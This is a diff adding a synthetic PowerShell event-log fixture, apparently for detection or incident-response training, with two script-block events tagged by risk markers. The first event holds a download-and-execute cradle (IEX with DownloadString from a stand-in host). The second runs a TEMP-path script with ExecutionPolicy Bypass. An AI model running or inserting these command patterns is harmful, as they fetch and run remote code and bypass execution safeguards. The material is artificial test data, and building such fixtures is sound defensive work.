@@ -1,0 +1,43 @@
+{
+  "source": "powershell_operational",
+  "events": [
+    {
+      "event_id": "ps-4104-001",
+      "timestamp": "2026-05-19T09:14:30Z",
+      "category": "powershell",
+      "source": "PowerShell Operational",
+      "event_type": "script_block",
+      "event_code": 4104,
+      "host": "WS-FIN-014",
+      "user": "noor.khaled",
+      "process_id": 5152,
+      "script_block_id": "7d95f7ef-2a41-4a52-a34d-127f6d189001",
+      "script_block_text": "IEX (New-Object Net.WebClient).DownloadString('https://example-update.test/stage.ps1')",
+      "risk_markers": [
+        "IEX",
+        "DownloadString",
+        "external_url"
+      ],
+      "timeline": true
+    },
+    {
+      "event_id": "ps-4104-002",
+      "timestamp": "2026-05-19T09:14:33Z",
+      "category": "powershell",
+      "source": "PowerShell Operational",
+      "event_type": "script_block",
+      "event_code": 4104,
+      "host": "WS-FIN-014",
+      "user": "noor.khaled",
+      "process_id": 5152,
+      "script_block_id": "7d95f7ef-2a41-4a52-a34d-127f6d189002",
+      "script_block_text": "$p = \"$env:TEMP\\nsf_update.ps1\"; Set-Content -Path $p -Value '# synthetic training payload'; powershell -ExecutionPolicy Bypass -File $p",
+      "risk_markers": [
+        "TEMP path",
+        "Set-Content",
+        "ExecutionPolicy Bypass"
+      ],
+      "timeline": true
+    }
+  ]
+}
